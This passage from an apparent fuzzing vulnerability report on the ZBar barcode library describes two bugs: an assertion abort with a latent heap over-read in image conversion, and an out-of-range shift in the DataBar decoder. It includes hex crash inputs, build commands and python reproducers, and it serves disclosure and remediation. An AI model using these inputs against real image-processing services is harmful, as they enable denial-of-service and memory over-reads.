+   "reproducer_command": "python3 -c \"import binascii; open('convert_003.bin','wb').write(binascii.unhexlify('30fa1a2222224950575e011c0104'))\" ; ./fuzz_convert convert_003.bin   # Build the target once (any Linux box with clang + a libFuzzer/aflpp driver, or the OSS-Fuzz base-builder image): git clone https://github.com/mchehab/zbar ; ./configure --disable-shared --enable-static --enable-codes=all ; make -C zbar  (gives zbar/.libs/libzbar.a) ; then clang -O1 -g -fsanitize=address,undefined -fno-sanitize-recover=all -I zbar/include harness_convert.c zbar/.libs/libzbar.a -lpthread -lm -o fuzz_convert (plus a main() that reads a file into LLVMFuzzerTestOneInput). The exact harness source is embedded in 'harness_source' of this report.",
+   "related_crash_files": [
+    {
+     "file": "convert_003.bin",
+     "size": 14,
+     "poc_hex": "30 fa 1a 22 22 22 49 50 57 5e 01 1c 01 04"
+    },
+    {
+     "file": "convert_011.bin",
+     "size": 240,
+     "poc_hex": "08 fb 00 3e 0b 30 55 7a 9f c4 e9 0e 33 58 7d a2 17 3c 61 86 ab d0 f5 1a 3f 64 89 ae d3 f8 1d 42 67 8c b1 d6 fb 20 45 6a 8f b4 d9 fe 23 48 6d 92 b7 dc 01 26 4b 70 95 ba df 04 29 4e 73 98 bd e2 07 2c 51 76 9b c0 e5 0a 2f 54 79 9e c3 e8 0d 32 57 7c a1 c6 eb 10 35 5a 7f a4 c9 ee 13 38 5d 82 a7 cc f1 16 3b 60 85 aa cf f4 19 3e 63 88 ad d2 f7 1c 41 66 8b b0 d5 fa 1f 44 69 8e b3 d8 fd 22 47 6c 91 b6 db 00 25 4a 6f 94 b9 de 03 28 4d 72 97 bc e1 06 2b 50 75 9a bf e4 09 2e 53 78 9d c2 e7 0c 31 56 7b a0 c5 ea 0f 34 59 7e a3 c8 ed 12 37 5c 81 a6 cb f0 15 3a 5f 84 a9 ce f3 18 3d 62 87 ac d1 f6 1b 40 65 8a af d4 f9 1e 43 68 8d b2 d7 fc 21 46 6b 90 b5 da ff 24 49 6e 93 b8 dd 02 27 4c 71 96 bb e0 05 2a 4f 74 99 be e3 08 2d 52"
+    },
+    {
+     "file": "convert_012.bin",
+     "size": 240,
+     "poc_hex": "08 fa 00 3e 0b 30 55 7a 9f c4 e9 0e 33 58 7d a2 17 3c 61 86 ab d0 f5 1a 3f 64 89 ae d3 f8 1d 42 67 8c b1 d6 fb 20 45 6a 8f b4 d9 fe 23 48 6d 92 b7 dc 01 26 4b 70 95 ba df 04 29 4e 73 98 bd e2 07 2c 51 76 9b c0 e5 0a 2f 54 79 9e c3 e8 0d 32 57 7c a1 c6 eb 10 35 5a 7f a4 c9 ee 13 38 5d 82 a7 cc f1 16 3b 60 85 aa cf f4 19 3e 63 88 ad d2 f7 1c 41 66 8b b0 d5 fa 1f 44 69 8e b3 d8 fd 22 47 6c 91 b6 db 00 25 4a 6f 94 b9 de 03 28 4d 72 97 bc e1 06 2b 50 75 9a bf e4 09 2e 53 78 9d c2 e7 0c 31 56 7b a0 c5 ea 0f 34 59 7e a3 c8 ed 12 37 5c 81 a6 cb f0 15 3a 5f 84 a9 ce f3 18 3d 62 87 ac d1 f6 1b 40 65 8a af d4 f9 1e 43 68 8d b2 d7 fc 21 46 6b 90 b5 da ff 24 49 6e 93 b8 dd 02 27 4c 71 96 bb e0 05 2a 4f 74 99 be e3 08 2d 52"
+    },
+    {
+     "file": "convert_014.bin",
+     "size": 240,
+     "poc_hex": "08 00 20 3e 0b 30 55 7a 9f c4 e9 0e 33 58 7d a2 17 3c 61 86 ab d0 f5 1a 3f 64 89 ae d3 f8 1d 42 67 8c b1 d6 fb 20 45 6a 8f b4 d9 fe 23 48 6d 92 b7 dc 01 26 4b 70 95 ba df 04 29 4e 73 98 bd e2 07 2c 51 76 9b c0 e5 0a 2f 54 79 9e c3 e8 0d 32 57 7c a1 c6 eb 10 35 5a 7f a4 c9 ee 13 38 5d 82 a7 cc f1 16 3b 60 85 aa cf f4 19 3e 63 88 ad d2 f7 1c 41 66 8b b0 d5 fa 1f 44 69 8e b3 d8 fd 22 47 6c 91 b6 db 00 25 4a 6f 94 b9 de 03 28 4d 72 97 bc e1 06 2b 50 75 9a bf e4 09 2e 53 78 9d c2 e7 0c 31 56 7b a0 c5 ea 0f 34 59 7e a3 c8 ed 12 37 5c 81 a6 cb f0 15 3a 5f 84 a9 ce f3 18 3d 62 87 ac d1 f6 1b 40 65 8a af d4 f9 1e 43 68 8d b2 d7 fc 21 46 6b 90 b5 da ff 24 49 6e 93 b8 dd 02 27 4c 71 96 bb e0 05 2a 4f 74 99 be e3 08 2d 52"
+    },
+    {
+     "file": "convert_019.bin",
+     "size": 19,
+     "poc_hex": "13 be be be be be be be be be be be be be 09 01 3e ea 7a"
+    }
+   ],
+   "crash_count": 5
+  },
+  {
+   "id": "vuln-3",
+   "title_zh": "ZBar zbar_image_convert reachable assertion abort (and latent heap over-read) in convert_yuv_pack (gray source -> packed YUV)",
+   "title_en": "ZBar zbar_image_convert reachable assertion abort (and latent heap over-read) in convert_yuv_pack (gray source -> packed YUV)",
+   "severity": "medium",
+   "type": "assertion_failure",
+   "sanitizer": "None (library assert -> SIGABRT); with -DNDEBUG the same path becomes an ASAN heap-buffer-overflow read",
+   "location": "convert_yuv_pack @ zbar/convert.c:408 (called from zbar_image_convert_resize zbar/convert.c:1056)",
+   "cwe": "CWE-617",
+   "root_cause_zh": "The library's own conversion dispatch table advertises 8-bit gray sources (Y800/GREY) to packed YUV destinations (YUYV/UYVY/YVYU/YUY2) as supported (conversions[GRAY][YUV_PACKED] = {24, convert_yuv_pack}), but convert_yuv_pack() assumes a 3-plane YUV source: it asserts src->datalen >= srcn + 2*srcn (srcn = width*height) because it then reads chroma planes at src->data+srcn and +srcm. For a gray source that invariant can never hold. With asserts enabled the process aborts (DoS); compiled with -DNDEBUG (the usual release setting) the guard is removed and the same code reads color planes past the end of the 1-byte-per-pixel gray buffer, becoming a genuine heap-buffer-overflow read.",
+   "root_cause_en": "The library's own conversion dispatch table advertises 8-bit gray sources (Y800/GREY) to packed YUV destinations (YUYV/UYVY/YVYU/YUY2) as supported (conversions[GRAY][YUV_PACKED] = {24, convert_yuv_pack}), but convert_yuv_pack() assumes a 3-plane YUV source: it asserts src->datalen >= srcn + 2*srcn (srcn = width*height) because it then reads chroma planes at src->data+srcn and +srcm. For a gray source that invariant can never hold. With asserts enabled the process aborts (DoS); compiled with -DNDEBUG (the usual release setting) the guard is removed and the same code reads color planes past the end of the 1-byte-per-pixel gray buffer, becoming a genuine heap-buffer-overflow read.",
+   "impact_zh": "An attacker who submits a grayscale image and requests conversion to a packed YUV format can (a) abort the process on assert-enabled builds (deterministic DoS), or (b) cause a heap-buffer-overflow read on NDEBUG release builds (information disclosure plus potential crash). It is reached directly from a legal public-API call advertised by the library's own dispatch table, with no malformed input required.",
+   "impact_en": "An attacker who submits a grayscale image and requests conversion to a packed YUV format can (a) abort the process on assert-enabled builds (deterministic DoS), or (b) cause a heap-buffer-overflow read on NDEBUG release builds (information disclosure plus potential crash). It is reached directly from a legal public-API call advertised by the library's own dispatch table, with no malformed input required.",
+   "remediation_zh": "Either remove the unsupported gray->packed-YUV combinations from the dispatch table, or make convert_yuv_pack() handle a single-plane (gray) source correctly (treat U/V as neutral 0x80 instead of reading at src->data+srcn). Do not rely on assert() for a security-relevant bound; use an explicit length check in all builds.",
+   "remediation_en": "Either remove the unsupported gray->packed-YUV combinations from the dispatch table, or make convert_yuv_pack() handle a single-plane (gray) source correctly (treat U/V as neutral 0x80 instead of reading at src->data+srcn). Do not rely on assert() for a security-relevant bound; use an explicit length check in all builds.",
+   "exploitation_zh": "Attack scenario: any program that accepts external images and calls zbar_image_convert(). The attacker crafts a gray source (Y800/GREY) with a packed YUV destination (YUYV/UYVY/YVYU/YUY2). Steps: set header byte data[0] to Y800/GREY and data[1] to a packed YUV format; this hits convert_yuv_pack and fails the assertion -> SIGABRT (rc=134). PoC: convert_000.bin (GREY 64x6 -> YUYV). Honest assessment: the directly demonstrated effect is a deterministic process abort (DoS). The out-of-bounds read only manifests in a -DNDEBUG build and is derived from source analysis (the pipeline did not build an NDEBUG binary in-container to capture it live; rebuild_ndebug.sh is provided with the exact same flags plus -DNDEBUG to reproduce it).",
+   "exploitation_en": "Attack scenario: any program that accepts external images and calls zbar_image_convert(). The attacker crafts a gray source (Y800/GREY) with a packed YUV destination (YUYV/UYVY/YVYU/YUY2). Steps: set header byte data[0] to Y800/GREY and data[1] to a packed YUV format; this hits convert_yuv_pack and fails the assertion -> SIGABRT (rc=134). PoC: convert_000.bin (GREY 64x6 -> YUYV). Honest assessment: the directly demonstrated effect is a deterministic process abort (DoS). The out-of-bounds read only manifests in a -DNDEBUG build and is derived from source analysis (the pipeline did not build an NDEBUG binary in-container to capture it live; rebuild_ndebug.sh is provided with the exact same flags plus -DNDEBUG to reproduce it).",
+   "trigger_paths": [
+    {
+     "path_name_zh": "convert_000.bin - GREY(64x6) -> YUYV, assertion failure",
+     "path_name_en": "convert_000.bin - GREY(64x6) -> YUYV, assertion failure",
+     "poc": "45-byte input. data[0]=0x01 -> src idx 1 = GREY (1 byte/px); data[1]=0x10 -> dst idx 6 = YUYV; data[2]=0x7f -> w=64; data[3]=0x05 -> h=6. srcn = 384; assert(src->datalen >= 3*srcn) i.e. 384 >= 1152 fails. hex: 01 10 7f 05 00 00 00 00 00 1d 00 00 00 00 00 00 00 00 00 e1 ff 3f ff ff e1 00 00 00 00 00 00 00 03 0a 11 02 01 ff 01 01 03 01 01 00 18",
+     "poc_hex": "01 10 7f 05 00 00 00 00 00 1d 00 00 00 00 00 00 00 00 00 e1 ff 3f ff ff e1 00 00 00 00 00 00 00 03 0a 11 02 01 ff 01 01 03 01 01 00 18",
+     "poc_file": "convert_000.bin",
+     "terminal_output": "Running LLVMFuzzerInitialize ...\ncontinue...\nfuzz_convert: /work/zbar-src/zbar/convert.c:408: void convert_yuv_pack(zbar_image_t *, const zbar_format_def_t *, const zbar_image_t *, const zbar_format_def_t *): Assertion `src->datalen >= srcn + 2 * srcn' failed.",
+     "exit_code": 134
+    },
+    {
+     "path_name_zh": "convert_001.bin - Y800(41x48) -> UYVY, assertion failure",
+     "path_name_en": "convert_001.bin - Y800(41x48) -> UYVY, assertion failure",
+     "poc": "10-byte input. data[0]=0x5a -> src idx 0 = Y800; data[1]=0x61 -> dst idx 7 = UYVY; data[2]=0x68 -> w=41; data[3]=0x6f -> h=48. srcn = 1968; assert(1968 >= 5904) fails. hex: 5a 61 68 6f 76 93 7d 76 93 7d",
+     "poc_hex": "5a 61 68 6f 76 93 7d 76 93 7d",
+     "poc_file": "convert_001.bin",
+     "terminal_output": "Running LLVMFuzzerInitialize ...\ncontinue...\nfuzz_convert: /work/zbar-src/zbar/convert.c:408: void convert_yuv_pack(zbar_image_t *, const zbar_format_def_t *, const zbar_image_t *, const zbar_format_def_t *): Assertion `src->datalen >= srcn + 2 * srcn' failed.",
+     "exit_code": 134
+    },
+    {
+     "path_name_zh": "convert_020.bin - Y800(59x1) -> YUY2, minimal assertion failure",
+     "path_name_en": "convert_020.bin - Y800(59x1) -> YUY2, minimal assertion failure",
+     "poc": "8-byte input. data[0]=0x32 -> src idx 0 = Y800; data[1]=0x09 -> dst idx 9 = YUY2; data[2]=0x7a -> w=59; data[3]=0x00 -> h=1. srcn = 59; assert(59 >= 177) fails. hex: 32 09 7a 00 00 01 00 00",
+     "poc_hex": "32 09 7a 00 00 01 00 00",
+     "poc_file": "convert_020.bin",
+     "terminal_output": "Running LLVMFuzzerInitialize ...\ncontinue...\nfuzz_convert: /work/zbar-src/zbar/convert.c:408: void convert_yuv_pack(zbar_image_t *, const zbar_format_def_t *, const zbar_image_t *, const zbar_format_def_t *): Assertion `src->datalen >= srcn + 2 * srcn' failed.",
+     "exit_code": 134
+    }
+   ],
+   "reproducer_command": "python3 -c \"import binascii; open('convert_000.bin','wb').write(binascii.unhexlify('01107f0500000000001d000000000000000000e1ff3fffffe100000000000000030a110201ff01010301010018'))\" ; ./fuzz_convert convert_000.bin   # To observe the latent over-read instead of the abort, rebuild libzbar with -DNDEBUG (rebuild_ndebug.sh): assert() is compiled out and ASAN reports heap-buffer-overflow READ in convert_yuv_pack. Build the target once (any Linux box with clang + a libFuzzer/aflpp driver, or the OSS-Fuzz base-builder image): git clone https://github.com/mchehab/zbar ; ./configure --disable-shared --enable-static --enable-codes=all ; make -C zbar  (gives zbar/.libs/libzbar.a) ; then clang -O1 -g -fsanitize=address,undefined -fno-sanitize-recover=all -I zbar/include harness_convert.c zbar/.libs/libzbar.a -lpthread -lm -o fuzz_convert (plus a main() that reads a file into LLVMFuzzerTestOneInput). The exact harness source is embedded in 'harness_source' of this report.",
+   "related_crash_files": [
+    {
+     "file": "convert_000.bin",
+     "size": 45,
+     "poc_hex": "01 10 7f 05 00 00 00 00 00 1d 00 00 00 00 00 00 00 00 00 e1 ff 3f ff ff e1 00 00 00 00 00 00 00 03 0a 11 02 01 ff 01 01 03 01 01 00 18"
+    },
+    {
+     "file": "convert_001.bin",
+     "size": 10,
+     "poc_hex": "5a 61 68 6f 76 93 7d 76 93 7d"
+    },
+    {
+     "file": "convert_004.bin",
+     "size": 10,
+     "poc_hex": "01 06 00 fe 0b 05 03 0a f6 17"
+    },
+    {
+     "file": "convert_008.bin",
+     "size": 240,
+     "poc_hex": "28 09 01 3e 0b 30 55 7a 9f c4 e9 0e 33 58 7d a2 17 3c 61 86 ab d0 f5 1a 3f 64 89 ae d3 f8 1d 42 67 8c b1 d6 fb 20 45 6a 8f b4 d9 fe 23 48 6d 92 b7 dc 01 26 4b 70 95 ba df 04 29 4e 73 98 bd e2 07 2c 51 76 9b c0 e5 0a 2f 54 79 9e c3 e8 0d 32 57 7c a1 c6 eb 10 35 5a 7f a4 c9 ee 13 38 5d 82 a7 cc f1 16 3b 60 85 aa cf f4 19 3e 63 88 ad d2 f7 1c 41 66 8b b0 d5 fa 1f 44 69 8e b3 d8 fd 22 47 6c 91 b6 db 00 25 4a 6f 94 b9 de 03 28 4d 72 97 bc e1 06 2b 50 75 9a bf e4 09 2e 53 78 9d c2 e7 0c 31 56 7b a0 c5 ea 0f 34 59 7e a3 c8 ed 12 37 5c 81 a6 cb f0 15 3a 5f 84 a9 ce f3 18 3d 62 87 ac d1 f6 1b 40 65 8a af d4 f9 1e 43 68 8d b2 d7 fc 21 46 6b 90 b5 da ff 24 49 6e 93 b8 dd 02 27 4c 71 96 bb e0 05 2a 4f 74 99 be e3 08 2d 52"
+    },
+    {
+     "file": "convert_010.bin",
+     "size": 240,
+     "poc_hex": "fb 08 01 3e 0b 30 55 7a 9f c4 e9 0e 33 58 7d a2 17 3c 61 86 ab d0 f5 1a 3f 64 89 ae d3 f8 1d 42 67 8c b1 d6 fb 20 45 6a 8f b4 d9 fe 23 48 6d 92 b7 dc 01 26 4b 70 95 ba df 04 29 4e 73 98 bd e2 07 2c 51 76 9b c0 e5 0a 2f 54 79 9e c3 e8 0d 32 57 7c a1 c6 eb 10 35 5a 7f a4 c9 ee 13 38 5d 82 a7 cc f1 16 3b 60 85 aa cf f4 19 3e 63 88 ad d2 f7 1c 41 66 8b b0 d5 fa 1f 44 69 8e b3 d8 fd 22 47 6c 91 b6 db 00 25 4a 6f 94 b9 de 03 28 4d 72 97 bc e1 06 2b 50 75 9a bf e4 09 2e 53 78 9d c2 e7 0c 31 56 7b a0 c5 ea 0f 34 59 7e a3 c8 ed 12 37 5c 81 a6 cb f0 15 3a 5f 84 a9 ce f3 18 3d 62 87 ac d1 f6 1b 40 65 8a af d4 f9 1e 43 68 8d b2 d7 fc 21 46 6b 90 b5 da ff 24 49 6e 93 b8 dd 02 27 4c 71 96 bb e0 05 2a 4f 74 99 be e3 08 2d 52"
+    },
+    {
+     "file": "convert_015.bin",
+     "size": 240,
+     "poc_hex": "00 10 00 00 0b 30 55 7a 9f c4 e9 0e 33 58 7d a2 17 3c 61 86 ab d0 f5 1a 3f 64 89 ae d3 f8 1d 42 67 8c b1 d6 fb 20 45 6a 8f b4 d9 fe 23 48 6d 92 b7 dc 01 26 4b 70 95 ba df 04 29 4e 73 98 bd e2 07 2c 51 76 9b c0 e5 0a 2f 54 79 9e c3 e8 0d 32 57 7c a1 c6 eb 10 35 5a 7f a4 c9 ee 13 38 5d 82 a7 cc f1 16 3b 60 85 aa cf f4 19 3e 63 88 ad d2 f7 1c 41 66 8b b0 d5 fa 1f 44 69 8e b3 d8 fd 22 47 6c 91 b6 db 00 25 4a 6f 94 b9 de 03 28 4d 72 97 bc e1 06 2b 50 75 9a bf e4 09 2e 53 78 9d c2 e7 0c 31 56 7b a0 c5 ea 0f 34 59 7e a3 c8 ed 12 37 5c 81 a6 cb f0 15 3a 5f 84 a9 ce f3 18 3d 62 87 ac d1 f6 1b 40 65 8a af d4 f9 1e 43 68 8d b2 d7 fc 21 46 6b 90 b5 da ff 24 49 6e 93 b8 dd 02 27 4c 71 96 bb e0 05 2a 4f 74 99 be e3 08 2d 52"
+    },
+    {
+     "file": "convert_016.bin",
+     "size": 8,
+     "poc_hex": "b5 09 01 3e 0b 30 55 7a"
+    },
+    {
+     "file": "convert_018.bin",
+     "size": 8,
+     "poc_hex": "b4 d8 fd 02 00 6c a1 b6"
+    },
+    {
+     "file": "convert_020.bin",
+     "size": 8,
+     "poc_hex": "32 09 7a 00 00 01 00 00"
+    }
+   ],
+   "crash_count": 9
+  },
+  {
+   "id": "vuln-4",
+   "title_zh": "ZBar DataBar Expanded decoder undefined behavior: shift exponent out of range (databar_postprocess_exp)",
+   "title_en": "ZBar DataBar Expanded decoder undefined behavior: shift exponent out of range (databar_postprocess_exp)",
+   "severity": "medium",
+   "type": "ubsan_shift_exponent",
+   "sanitizer": "UndefinedBehaviorSanitizer (-fsanitize=undefined -fsanitize-trap=undefined) -> SIGILL trap",
+   "location": "databar_postprocess_exp (inlined) <-> match_segment_exp @ zbar/decoder/databar.c:789, reached from _zbar_decode_databar zbar/decoder/databar.c:1230",
+   "cwe": "CWE-758",
+   "root_cause_zh": "The DataBar Expanded post-processor databar_postprocess_exp() extracts variable-length bit fields from the symbol's element-width sequence. The bit-feed macro FEED_BITS(b) replenishes the accumulator with while (i < b && len), where len is the symbol length budget; once len is drained to 0 the replenish loop stops, yet subsequent fixed bit-field extractions still evaluate (d >> i) / (d >> (--i)) where i is derived from the encodation nibble and can be decremented below zero (or reach/pass 64). Shifting a 64-bit unsigned long by an out-of-range exponent is undefined behavior (CWE-758); this build uses -fsanitize-trap=undefined, so the check compiles to a UBSAN trap instruction (ud1, imm 0x14 = shift-exponent) and the process dies with SIGILL.",
+   "root_cause_en": "The DataBar Expanded post-processor databar_postprocess_exp() extracts variable-length bit fields from the symbol's element-width sequence. The bit-feed macro FEED_BITS(b) replenishes the accumulator with while (i < b && len), where len is the symbol length budget; once len is drained to 0 the replenish loop stops, yet subsequent fixed bit-field extractions still evaluate (d >> i) / (d >> (--i)) where i is derived from the encodation nibble and can be decremented below zero (or reach/pass 64). Shifting a 64-bit unsigned long by an out-of-range exponent is undefined behavior (CWE-758); this build uses -fsanitize-trap=undefined, so the check compiles to a UBSAN trap instruction (ud1, imm 0x14 = shift-exponent) and the process dies with SIGILL.",
+   "impact_zh": "An attacker who feeds a barcode (or a raw scan sample) that is recognised as DataBar Expanded drives the decoder into this path and performs an out-of-range shift. On hardened builds with UBSAN trap the process dies with SIGILL (DoS); on ordinary builds the shift yields a garbage value that is fed back into the decoder's width/index arithmetic, which can produce incorrect decodes or a downstream memory-safety issue. It is genuine undefined behavior per UBSAN.",
+   "impact_en": "An attacker who feeds a barcode (or a raw scan sample) that is recognised as DataBar Expanded drives the decoder into this path and performs an out-of-range shift. On hardened builds with UBSAN trap the process dies with SIGILL (DoS); on ordinary builds the shift yields a garbage value that is fed back into the decoder's width/index arithmetic, which can produce incorrect decodes or a downstream memory-safety issue. It is genuine undefined behavior per UBSAN.",
+   "remediation_zh": "Clamp the variable-length bit-field shift amount i to [0,63] in databar_postprocess_exp(), or route every (d >> i) extraction through a helper that verifies 0 <= i < 64. Also make FEED_BITS signal an error (rather than letting the code proceed) when the length budget len is exhausted. This mirrors upstream hardening of the DataBar bit-field reads around CVE-2023-40889.",
+   "remediation_en": "Clamp the variable-length bit-field shift amount i to [0,63] in databar_postprocess_exp(), or route every (d >> i) extraction through a helper that verifies 0 <= i < 64. Also make FEED_BITS signal an error (rather than letting the code proceed) when the length budget len is exhausted. This mirrors upstream hardening of the DataBar bit-field reads around CVE-2023-40889.",
+   "exploitation_zh": "Attack scenario: a scanner or decoding service processes an attacker-controllable barcode image; the fuzz_scan_y harness feeds each byte directly as an intensity sample to zbar_scan_y(), i.e. a pure decode path with no image geometry gate. Steps: craft an element-width sequence that is recognised as a DataBar Expanded segment and make the length budget len run out early, so control reaches the out-of-range shift. PoC: scan_y_000.bin (614-byte sample). Honest assessment: this entry proves undefined behavior (out-of-range shift). It is real UB and crashes trap-instrumented builds, but it has not been weaponised into controllable memory corruption or code execution; the practical impact is primarily DoS plus potential downstream arithmetic/memory issues.",
+   "exploitation_en": "Attack scenario: a scanner or decoding service processes an attacker-controllable barcode image; the fuzz_scan_y harness feeds each byte directly as an intensity sample to zbar_scan_y(), i.e. a pure decode path with no image geometry gate. Steps: craft an element-width sequence that is recognised as a DataBar Expanded segment and make the length budget len run out early, so control reaches the out-of-range shift. PoC: scan_y_000.bin (614-byte sample). Honest assessment: this entry proves undefined behavior (out-of-range shift). It is real UB and crashes trap-instrumented builds, but it has not been weaponised into controllable memory corruption or code execution; the practical impact is primarily DoS plus potential downstream arithmetic/memory issues.",
+   "trigger_paths": [
+    {
+     "path_name_zh": "scan_y_000.bin - DataBar Expanded out-of-range shift (SIGILL trap)",
+     "path_name_en": "scan_y_000.bin - DataBar Expanded out-of-range shift (SIGILL trap)",
+     "poc": "614-byte intensity-sample stream (each byte = one zbar_scan_y() sample). Crash occurs at databar_postprocess_exp via match_segment_exp zbar/decoder/databar.c:789. UBSAN trap PC offset 0x133910 (recovered with the sigill_shim LD_PRELOAD); the trampoline is the shift-exponent check (ud1 imm 0x14). hex (1228 hex chars): 05 80 80 80 ff ff ff f9 ff ff ff 80 ff 0e 00 03 03 03 03 03 03 03 03 03 03 03 03 03 03 01 03 02 22 ff ff ff ff ff ff ff 80 80 80 80 ff ff ff f9 ff ff ff ff 00 7f ff 00 00 00 00 00 ff 00 7f ff 00 ff 00 15 00 00 00 ff ff ff ff ff 00 00 00 00 00 00 00 00 00 0d fa 00 00 00 00 00 ff ff ff 80 00 ff ff 00 00 00 00 00 00 00 00 ff 00 00 ff ff ff ff 00 00 ff ff 00 00 00 00 00 00 00 dc dd de df e0 e1 e2 e3 ff 00 00 00 01 00 ff ff 00 00 00 00 ff ff ff ff ff ff ff ff 00 00 ff ff 00 ff ff ff 00 5a 00 00 00 ff ff 64 02 00 00 ff 00 ff ff ff 00 00 ff ff ff ff 00 00 ff ff ec fe ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff 41 41 41 4a 4b 4c ff ff ff ff ff 00 00 ff ff 33 00 00 0d ff ff ff ff 00 00 ff ff 00 00 00 00 00 00 ff ff 00 00 ff 7f ff ff ff ff 00 00 00 00 0b 00 00 00 00 00 ff f4 ff ff 00 7f 00 00 ff 00 00 00 00 ff ff ff ff ff 00 00 7f 01 03 10 01 03 03 01 03 01 00 00 ff 00 00 00 00 ff cd 00 ff 7f ff ff ff ff 04 00 00 00 0b 00 00 00 00 00 00 01 dc 00 ff ff 10 00 00 00 00 02 01 01 01 ff ff ff 00 98 00 ff ff 00 08 e4 ff ff 00 00 ff a4 00 ff ff ff ff ff ff 00 00 ff ff 00 04 00 00 00 00 11 00 00 0b 00 00 00 00 02 ff 00 00 00 00 00 ff 00 7f 00 00 ff 00 00 00 00 ff ff ff 00 00 ff 00 00 ff 7f ff ff ff 00 00 00 00 00 00 00 00 00 01 01 00 f3 00 ff ff 00 1f 00 00 ff ff ff ff ff ff ff ff 00 02 01 01 01 ff ff ff 00 98 00 ff ff 00 08 e4 ff ff 00 00 ff a4 00 00 00 00 00 00 ff ff 00 00 ff 7f 03 03 03 03 00 01 ff ff ff ff ff ff ff ff ff ff 80 80 80 80 ff ff ff f9 ff 7f ff ff 1a ff ff ff 00 00 00 00 ff ff ff ff ff 00 20 ff 00 3c 3d 3e 3f 40 41 41 41 41 41 5a 00 00 00 ff ff 64 00 00 00 ff 00 00 ff fc ff ff ff ff 41 41 41 4a 4b 4c 4d 4e 4f 50 51 7f ff ff ff ff 00 b4 b9 00 00 ff ff ff ff ff 00 ff ff 00 00 00 00 00 00 ff ff 00 00 ff ff 00 00 00 00 ff ff f7 00 17 ff 00 00 ff 00 00",
+     "poc_hex": "05 80 80 80 ff ff ff f9 ff ff ff 80 ff 0e 00 03 03 03 03 03 03 03 03 03 03 03 03 03 03 01 03 02 22 ff ff ff ff ff ff ff 80 80 80 80 ff ff ff f9 ff ff ff ff 00 7f ff 00 00 00 00 00 ff 00 7f ff 00 ff 00 15 00 00 00 ff ff ff ff ff 00 00 00 00 00 00 00 00 00 0d fa 00 00 00 00 00 ff ff ff 80 00 ff ff 00 00 00 00 00 00 00 00 ff 00 00 ff ff ff ff 00 00 ff ff 00 00 00 00 00 00 00 dc dd de df e0 e1 e2 e3 ff 00 00 00 01 00 ff ff 00 00 00 00 ff ff ff ff ff ff ff ff 00 00 ff ff 00 ff ff ff 00 5a 00 00 00 ff ff 64 02 00 00 ff 00 ff ff ff 00 00 ff ff ff ff 00 00 ff ff ec fe ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff ff 41 41 41 4a 4b 4c ff ff ff ff ff 00 00 ff ff 33 00 00 0d ff ff ff ff 00 00 ff ff 00 00 00 00 00 00 ff ff 00 00 ff 7f ff ff ff ff 00 00 00 00 0b 00 00 00 00 00 ff f4 ff ff 00 7f 00 00 ff 00 00 00 00 ff ff ff ff ff 00 00 7f 01 03 10 01 03 03 01 03 01 00 00 ff 00 00 00 00 ff cd 00 ff 7f ff ff ff ff 04 00 00 00 0b 00 00 00 00 00 00 01 dc 00 ff ff 10 00 00 00 00 02 01 01 01 ff ff ff 00 98 00 ff ff 00 08 e4 ff ff 00 00 ff a4 00 ff ff ff ff ff ff 00 00 ff ff 00 04 00 00 00 00 11 00 00 0b 00 00 00 00 02 ff 00 00 00 00 00 ff 00 7f 00 00 ff 00 00 00 00 ff ff ff 00 00 ff 00 00 ff 7f ff ff ff 00 00 00 00 00 00 00 00 00 01 01 00 f3 00 ff ff 00 1f 00 00 ff ff ff ff ff ff ff ff 00 02 01 01 01 ff ff ff 00 98 00 ff ff 00 08 e4 ff ff 00 00 ff a4 00 00 00 00 00 00 ff ff 00 00 ff 7f 03 03 03 03 00 01 ff ff ff ff ff ff ff ff ff ff 80 80 80 80 ff ff ff f9 ff 7f ff ff 1a ff ff ff 00 00 00 00 ff ff ff ff ff 00 20 ff 00 3c 3d 3e 3f 40 41 41 41 41 41 5a 00 00 00 ff ff 64 00 00 00 ff 00 00 ff fc ff ff ff ff 41 41 41 4a 4b 4c 4d 4e 4f 50 51 7f ff ff ff ff 00 b4 b9 00 00 ff ff ff ff ff 00 ff ff 00 00 00 00 00 00 ff ff 00 00 ff ff 00 00 00 00 ff ff f7 00 17 ff 00 00 ff 00 00",
+     "poc_file": "scan_y_000.bin",
+     "terminal_output": "Running LLVMFuzzerInitialize ...\ncontinue...\n/bin/bash: line 16: 568406 Illegal instruction     ./build/fuzz_scan_y afl_crashes/scan_y_000.bin\nEXIT_CODE=132\n[SIGILL = UBSAN trap instruction ud1 imm=0x14 -> shift-exponent]",
+     "exit_code": 132
+    }
+   ],
+   "reproducer_command": "python3 -c \"import binascii; open('scan_y_000.bin','wb').write(binascii.unhexlify('05808080fffffff9ffffff80ff0e00030303030303030303030303030301030222ffffffffffffff80808080fffffff9ffffffff007fff0000000000ff007fff00ff0015000000ffffffffff0000000000000000000dfa0000000000ffffff8000ffff0000000000000000ff0000ffffffff0000ffff00000000000000dcdddedfe0e1e2e3ff0000000100ffff00000000ffffffffffffffff0000ffff00ffffff005a000000ffff64020000ff00ffffff0000ffffffff0000ffffecfeffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff4141414a4b4cffffffffff0000ffff3300000dffffffff0000ffff000000000000ffff0000ff7fffffffff000000000b0000000000fff4ffff007f0000ff00000000ffffffffff00007f0103100103030103010000ff00000000ffcd00ff7fffffffff040000000b00000000000001dc00ffff100000000002010101ffffff009800ffff0008e4ffff0000ffa400ffffffffffff0000ffff0004000000001100000b0000000002ff0000000000ff007f0000ff00000000ffffff0000ff0000ff7fffffff000000000000000000010100f300ffff001f0000ffffffffffffffff0002010101ffffff009800ffff0008e4ffff0000ffa4000000000000ffff0000ff7f030303030001ffffffffffffffffffff80808080fffffff9ff7fffff1affffff00000000ffffffffff0020ff003c3d3e3f4041414141415a000000ffff64000000ff0000fffcffffffff4141414a4b4c4d4e4f50517fffffffff00b4b90000ffffffffff00ffff000000000000ffff0000ffff00000000fffff70017ff0000ff0000'))\" ; ./fuzz_scan_y scan_y_000.bin   # dies with SIGILL (exit 132) at the shift-exponent check. Build the target once (any Linux box with clang + a libFuzzer/aflpp driver, or the OSS-Fuzz base-builder image): git clone https://github.com/mchehab/zbar ; ./configure --disable-shared --enable-static --enable-codes=all ; make -C zbar  (gives zbar/.libs/libzbar.a) ; then clang -O1 -g -fsanitize=address,undefined -fno-sanitize-recover=all -I zbar/include harness_convert.c zbar/.libs/libzbar.a -lpthread -lm -o fuzz_convert 